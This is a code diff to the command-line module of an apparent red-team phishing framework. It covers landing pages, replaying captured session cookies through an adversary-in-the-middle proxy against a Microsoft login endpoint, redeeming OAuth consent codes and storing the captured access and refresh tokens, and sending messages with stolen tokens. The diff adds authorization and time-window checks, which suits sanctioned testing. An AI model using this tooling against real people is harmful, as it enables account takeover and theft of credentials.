@@ -78,7 +78,7 @@ def cmd_recon_dns(args) -> int:
 
 
 def cmd_recon_subdomains(args) -> int:
-    from .recon.collect import dns_inventory, subdomains_crtsh
+    from .recon.collect import subdomains_crtsh
     scope = _scope(args)
     names = subdomains_crtsh(args.domain, scope)
     store = _store(args)
@@ -228,7 +228,7 @@ def cmd_pretext_show(args) -> int:
 
 
 def cmd_pretext_preview(args) -> int:
-    from .pretext.engine import Library, preview, render_email, render_vishing
+    from .pretext.engine import Library, preview, render_vishing
     lib = Library()
     pretext = lib.get(args.id)
     if pretext["channel"] == "voice":
@@ -281,7 +281,7 @@ def cmd_campaign_targets(args) -> int:
     scope = _scope(args)
     store = _store(args)
     drafts = build_drafts(store, scope, args.name, base_url=args.base_url,
-                          limit=args.limit, min_score=args.min_score)
+                          limit=args.limit, min_score=args.min_score, mint=False)
     _j([{"email": d["person"]["email"], "name": d["person"].get("name", ""), "token": d["token"],
          "subject": d["draft"].subject, "variant": d["draft"].variant,
          "lint": d["draft"].lint, "link": d["draft"].link} for d in drafts])
@@ -356,12 +356,19 @@ def cmd_phish_links(args) -> int:
 def cmd_landing_serve(args) -> int:
     from .phish.landing import Landing, LandingConfig
     store = _store(args)
+    engagement_name = getattr(args, "engagement", "") or ""
+    if getattr(args, "scope", None):
+        # With a scope supplied, startup is window-gated and the engagement
+        # defaults to the RoE (no cross-engagement campaign ambiguity).
+        _scope_obj = _scope(args)
+        _scope_obj.check_window()
+        engagement_name = engagement_name or _scope_obj.engagement
     certfile, keyfile = args.cert or "", args.key or ""
     if certfile.startswith("auto:"):
         from .infra.acme import resolve_cert
         certfile, keyfile = resolve_cert(certfile)
     cfg = LandingConfig(
-        campaign=args.campaign, engagement=getattr(args, "engagement", "") or "",
+        campaign=args.campaign, engagement=engagement_name,
         host=args.host, port=args.port,
         external_base=args.base_url or "", brand=args.brand, product=args.product,
         theme=args.theme, mode=args.mode, redirect_after=args.redirect_after or "",
@@ -452,8 +459,19 @@ def cmd_aitm_replay(args) -> int:
     """Rebuild cookie jars from stored captures and test session validity."""
     from .aitm.proxy import Proxy, ProxyConfig
     store = _store(args)
+    if getattr(args, "authorization", "") or getattr(args, "scope", None):
+        # Replaying a captured session against the live IdP is a consequential
+        # action: require the RoE + matching authorization + open window.
+        scope = _scope(args)
+        scope.check_live_authorization(getattr(args, "authorization", "") or "")
+        scope.check_window()
+    from .util import resolve_egress_proxy as _resolve_egress
+
+    egress_template = getattr(args, "egress_proxy", "") or os.environ.get("SEGF_EGRESS_PROXY", "")
+    egress_proxy, _sess = _resolve_egress(egress_template)
     cfg = ProxyConfig(upstream=args.upstream, public_base=args.public_base,
-                      engagement=args.engagement or "", campaign=args.campaign or "")
+                      engagement=args.engagement or "", campaign=args.campaign or "",
+                      egress_proxy=egress_proxy)
     proxy = Proxy(cfg, store)
     # Rebuild jars from campaign-filtered captures in chronological order so
     # the LATEST capture per IP wins (never another engagement's jar).
@@ -470,7 +488,8 @@ def cmd_aitm_replay(args) -> int:
             continue
         data = json.loads(cap["data"] or "{}")
         cookies = data.get("cookies") or {}
-        if isinstance(cookies, dict) and cookies:
+        if isinstance(cookies, dict):
+            # Empty dicts are tombstones (jar cleared): honour them.
             jar_key = cap.get("token") or data.get("jar") or cap["remote_ip"]
             proxy.jars[jar_key] = dict(cookies)
     if args.ip:
@@ -792,7 +811,6 @@ def cmd_oauth_consent_link(args) -> int:
 
 def cmd_oauth_consent_redeem(args) -> int:
     from .identity.consent import redeem_consent_code
-    from .identity.device import provider_for_row
     from .identity.providers import exchange_auth_code
     from .util import redact_secret
     scope = _scope(args)
@@ -813,11 +831,37 @@ def cmd_oauth_consent_redeem(args) -> int:
     token = exchange_auth_code(provider, args.client_id, args.code, args.redirect_uri,
                                code_verifier=args.code_verifier, client_secret=secret,
                                scopes=scopes, proxies=getattr(args, "egress_proxy", "") or "")
-    _j({"status": "complete", "provider": provider.name, "scopes": token.get("scopes", ""),
-        "expires_at": token.get("expires_at"),
+    claims = token.get("claims") or {}
+    # Persist the grant against the engagement (codes are single-use — never
+    # exchange and discard). --campaign optionally binds it to a campaign.
+    eng = store.engagement(scope.engagement)
+    token_id = 0
+    campaign_id = None
+    if getattr(args, "campaign", "") and eng:
+        camp = store.campaign(args.campaign, int(eng["id"]))
+        campaign_id = int(camp["id"]) if camp else None
+    if eng:
+        token_id = store.add_token_record(
+            int(eng["id"]), provider.name, "consent",
+            campaign_id=campaign_id, client_id=args.client_id, tenant=provider.tenant,
+            scopes=token.get("scopes", ""), status="complete",
+            access_token=token.get("access_token", ""), refresh_token=token.get("refresh_token", ""),
+            id_token=token.get("id_token", ""), token_type=token.get("token_type", "Bearer"),
+            expires_at=token.get("expires_at"),
+            meta={"claims_email": claims.get("email") or claims.get("upn") or ""})
+        if campaign_id:
+            store.add_capture(campaign_id, "oauth_token",
+                              {"provider": provider.name, "kind": "consent", "flow_id": token_id,
+                               "scopes": token.get("scopes", ""), "expires_at": token.get("expires_at"),
+                               "access_token": token.get("access_token", ""),
+                               "refresh_token": token.get("refresh_token", ""),
+                               "id_token": token.get("id_token", ""),
+                               "claims_email": claims.get("email") or claims.get("upn") or ""})
+    _j({"status": "complete", "token_id": token_id, "provider": provider.name,
+        "scopes": token.get("scopes", ""), "expires_at": token.get("expires_at"),
+        "claims_email": claims.get("email") or claims.get("upn") or "",
         "access": redact_secret(token.get("access_token", "")),
-        "refresh": redact_secret(token.get("refresh_token", "")),
-        "note": "manual redeem is stateless; tokens were printed redacted only — use --flow-id to persist"})
+        "refresh": redact_secret(token.get("refresh_token", ""))})
     return 0
 
 
@@ -969,7 +1013,7 @@ def cmd_tokenops_run(args) -> int:
     if getattr(args, "out", ""):
         Path(args.out).write_text(json.dumps(summary, indent=2, ensure_ascii=False), encoding="utf-8")
     _j(summary)
-    return 0
+    return 3 if summary.get("status") == "error" else 0
 
 
 def cmd_tokenops_deliver(args) -> int:
@@ -981,26 +1025,21 @@ def cmd_tokenops_deliver(args) -> int:
     if int(row["engagement_id"]) != int(eng["id"]):
         raise SystemExit("token row belongs to a different engagement than --scope")
     via = args.via
+    scope.check_channel({"mail": "email", "calendar": "calendar",
+                         "teams": "teams", "sharepoint": "sharepoint"}[via])
     step: dict[str, Any] = {"name": "deliver", "action": ""}
     if via == "mail":
-        scope.check_channel("email") if "email" in (scope.channels or []) else None
         step.update(action="send_mail", to=list(args.to or []),
                     subject=args.subject or "Document", body_text=args.body or "",
                     body_html=args.body_html or "")
     elif via == "calendar":
-        if "calendar" in (scope.channels or []):
-            scope.check_channel("calendar")
         step.update(action="calendar_invite", subject=args.subject or "Meeting",
                     start=args.start or "", end=args.end or "",
                     attendees=list(args.to or []), body=args.body or "")
     elif via == "teams":
-        if "teams" in (scope.channels or []):
-            scope.check_channel("teams")
         step.update(action="teams_message", to=args.to[0] if args.to else "",
                     text_html=args.body_html or args.body or "")
     elif via == "sharepoint":
-        if "sharepoint" in (scope.channels or []):
-            scope.check_channel("sharepoint")
         step.update(action="sharepoint_invite", drive_id=args.drive_id or "",
                     item_id=args.item_id or "", to=list(args.to or []),
                     message=args.message or args.body or "", role=args.role or "read")
@@ -1014,7 +1053,7 @@ def cmd_tokenops_deliver(args) -> int:
                            gmail_base=getattr(args, "gmail_base", "") or "",
                            client_secret=secret)
     _j(summary)
-    return 0
+    return 3 if summary.get("status") == "error" else 0
 
 
 def cmd_fatigue_run(args) -> int:
@@ -1104,8 +1143,8 @@ def build_parser() -> argparse.ArgumentParser:
         return sp
 
     # engage / scope
-    sp = add("scope-show", cmd_scope_show, help="validate and print a scope file")
-    sp = add("engage-create", cmd_engage_create, help="register an engagement from --scope")
+    add("scope-show", cmd_scope_show, help="validate and print a scope file")
+    add("engage-create", cmd_engage_create, help="register an engagement from --scope")
     add("engage-list", cmd_engage_list, help="list engagements")
 
     # recon
@@ -1215,6 +1254,7 @@ def build_parser() -> argparse.ArgumentParser:
     v.add_argument("--upstream", default="https://login.microsoftonline.com"); v.add_argument("--public-base", default="http://127.0.0.1:8443")
     v.add_argument("--engagement"); v.add_argument("--campaign"); v.add_argument("--ip")
     v.add_argument("--egress-proxy", default="")
+    v.add_argument("--authorization", default="", help="RoE reference (required with --scope; replays are live IdP actions)")
 
     # oauth / devicecode / tokenops / fatigue
     op = sub.add_parser("oauth", help="OAuth token operations (device code, consent grants)")
@@ -1237,6 +1277,7 @@ def build_parser() -> argparse.ArgumentParser:
     _provider_args(y); y.add_argument("--flow-id", type=int, default=0); y.add_argument("--code", required=True)
     y.add_argument("--client-id", default=""); y.add_argument("--redirect-uri", default="")
     y.add_argument("--code-verifier", default=""); y.add_argument("--scope", action="append", default=[])
+    y.add_argument("--campaign", default="", help="optionally bind a manual redeem to a campaign")
     y.add_argument("--client-secret-env", default="SEGF_OAUTH_CLIENT_SECRET"); y.add_argument("--egress-proxy", default="")
     y.add_argument("--authorization", required=True)
     y = oadd("tokens", cmd_oauth_tokens, help="list captured token rows (redacted)")
